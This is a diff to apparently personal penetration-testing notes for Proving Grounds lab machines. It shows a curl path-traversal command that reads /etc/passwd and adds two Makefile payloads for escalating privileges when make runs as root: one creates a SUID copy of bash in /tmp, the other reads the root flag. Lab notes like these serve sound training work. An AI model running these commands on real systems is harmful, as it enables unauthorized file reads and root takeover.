@@ -10,3 +10,19 @@ Clue (PG): By supplying the path-as-is parameter in curl, curl can be used to ex
 ```
 curl --path-as-is http://<ip>:3000/../../../../../../../../etc/passwd
 ```
+
+SPX(PG): If you are allowed to perform make as root on a specific directory, it is possible to change the makefile and archive privesc:
+
+```
+Payload#1: Making a /bin/bash with SUID bit
+
+printf 'install:\n\t/bin/cp /bin/bash /tmp/rootbash\n\t/bin/chmod 4755 /tmp/rootbash\n' > Makefile
+[After making the file]
+cd /tmp
+./rootbash -p
+
+Payload#2: Directly Reading the flag
+printf 'install:\n\t/bin/cat /root/proof.txt' > Makefile
+[After making the file, the flag appears in stout]
+
+```
